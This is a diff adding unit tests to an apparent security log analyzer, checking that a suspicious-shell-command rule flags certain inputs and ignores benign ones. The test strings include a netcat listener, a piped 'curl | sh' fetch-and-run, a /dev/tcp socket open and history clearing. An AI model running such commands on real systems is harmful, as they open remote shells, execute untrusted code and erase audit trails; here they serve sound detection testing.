@@ -110,3 +110,22 @@ def test_invalid_user_brute_force_still_detected():
     found = [f for f in analyze(_invalid_user_attempts(5)) if f.rule == "brute_force_success"]
     assert len(found) == 1
     assert found[0].summary.startswith("5 failed logons")
+
+
+def _shell_findings(*commands):
+    base = datetime(2026, 1, 1, tzinfo=timezone.utc)
+    events = [
+        TimelineEvent(base + timedelta(seconds=i), "shell", "h", "shell_command", cmd, actor="u")
+        for i, cmd in enumerate(commands)
+    ]
+    return [f for f in analyze(Timeline(events)) if f.rule == "suspicious_shell_command"]
+
+
+def test_suspicious_shell_matches_real_tools():
+    commands = ["nc -lvp 4444", "sudo nc 10.0.0.1 80", "wget http://x/y", "curl -s http://x | sh",
+                "exec 3<>/dev/tcp/10.0.0.1/80", "history -c", "chmod +x a.sh", "crontab -e"]
+    assert len(_shell_findings(*commands)) == len(commands)
+
+
+def test_suspicious_shell_ignores_words_that_merely_contain_a_token():
+    assert _shell_findings("rsync -av /a /b", "sync", "ls", "git log --oneline", "mycurl --help") == []
